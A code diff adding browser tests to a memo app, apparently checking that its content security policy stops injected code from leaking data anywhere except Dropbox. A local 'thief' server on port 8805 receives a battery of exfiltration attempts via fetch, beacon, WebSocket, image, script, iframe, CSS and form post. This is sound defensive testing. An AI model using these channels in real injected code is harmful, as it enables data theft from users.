@@ -41,6 +41,37 @@ async function openFile(page, title, name, mimeType, buffer) {
   return n;
 }
 
+/** 화면에 나쁜 코드가 끼어들었다고 치고, 여러 방법으로 다른 서버에 데이터를 보내 본다. 도착한 수를 돌려준다. */
+let stolen = [];
+const thief = createServer((q, r) => {
+  if (q.url === '/blank') return r.writeHead(200, { 'content-type': 'text/html' }).end('<!doctype html><body>');
+  stolen.push(q.url);
+  r.writeHead(200, { 'access-control-allow-origin': '*' }).end('window.hacked = true');
+}).listen(8805);
+async function leaks(page) {
+  stolen = [];
+  const ran = await page.evaluate(async () => {
+    const to = (w) => `http://localhost:8805/${w}`;
+    await fetch(to('fetch')).catch(() => {});
+    navigator.sendBeacon(to('beacon'), 'x');
+    try { new WebSocket('ws://localhost:8805/ws'); } catch { /* 막히면 예외가 난다 */ }
+    const add = (tag, set) => { const e = document.createElement(tag); set(e); document.body.append(e); return e; };
+    const all = [
+      add('img', (e) => { e.src = to('img'); }),
+      add('script', (e) => { e.src = to('script'); }),
+      add('script', (e) => { e.textContent = 'window.hacked = true'; }),
+      add('iframe', (e) => { e.src = to('iframe'); }),
+      add('div', (e) => { e.style.backgroundImage = `url(${to('css')})`; e.style.height = '9px'; }),
+      add('form', (e) => { e.action = to('form'); e.target = 'x'; e.method = 'post'; })
+    ];
+    all[5].submit();
+    await new Promise((r) => setTimeout(r, 800));
+    all.forEach((e) => e.remove());
+    return !!window.hacked;
+  });
+  return [...stolen, ...(ran ? ['코드 실행'] : [])];
+}
+
 // 1. 웹판: 하위 주소(…github.io/rememo/)에 올린 것과 같게 한다
 const v1 = mkdtempSync(join(tmpdir(), 'rememo-'));
 const v2 = mkdtempSync(join(tmpdir(), 'rememo-'));
@@ -73,6 +104,13 @@ try {
   await page.goto('http://localhost:8796/rememo/');
   await page.evaluate(() => navigator.serviceWorker.ready);
   await page.waitForTimeout(500);
+  const blank = await ctx.newPage();
+  await blank.goto('http://localhost:8805/blank');
+  const open = await leaks(blank);
+  ok('(견줄 것) 막지 않은 화면에서는 모두 새어 나간다', open.length >= 8, open.join());
+  await blank.close();
+  const web = await leaks(page);
+  ok('웹판은 드롭박스 말고 다른 곳으로 데이터를 보낼 수 없다', !web.length, web.join());
   await ctx.setOffline(true);
   srv.closeAllConnections();
   await page.reload();
@@ -110,12 +148,25 @@ try {
   ok('PC판에서 PDF를 연다', await openFile(f, 'PDF', 'a.pdf', 'application/pdf', pdf) > 100);
   ok('PC판에서 도면을 연다', await openFile(f, '도면', 'b.dxf', '', dxf) > 100);
   if (process.env.DWG) ok('PC판에서 DWG를 연다', await openFile(f, 'DWG', 'c.dwg', '', readFileSync(process.env.DWG)) > 100);
+  // 읽지 못하는 파일이라도 읽기 프로그램 자체는 막히지 않고 돌아야 한다
+  const warned = [];
+  f.on('console', (m) => warned.push(m.text()));
+  await f.getByRole('button', { name: '새 메모' }).first().click();
+  const [fc] = await Promise.all([f.waitForEvent('filechooser'), f.getByRole('button', { name: /파일 첨부/ }).click()]);
+  await fc.setFiles({ name: '깨짐.dwg', mimeType: '', buffer: Buffer.from('AC1032 broken') });
+  await f.getByText('미리보기를 만들지 못했습니다').waitFor();
+  await f.locator('.editor-top').getByRole('button', { name: '닫기' }).click();
+  ok('PC판에서 DWG 읽기 프로그램이 돈다', warned.some((w) => w.includes('도면을 읽지 못했습니다')) && !warned.some((w) => w.includes('Content Security Policy')), warned.join(' | '));
   await f.screenshot({ path: `${out}/60-single.png` });
+  await one.setOffline(false);
+  const pcLeaks = await leaks(f);
+  ok('PC판도 드롭박스 말고 다른 곳으로 데이터를 보낼 수 없다', !pcLeaks.length, pcLeaks.join());
   ok('PC판 화면 오류 없음', !bad.length, bad.join(' | '));
 } catch (e) {
   ok('끝까지 진행', false, e.message.split('\n').slice(0, 5).join(' | '));
 }
 await browser.close();
 srv.close();
+thief.close();
 console.log(failed ? `\n실패 ${failed}건` : '\n모두 통과');
 process.exit(failed ? 1 : 0);
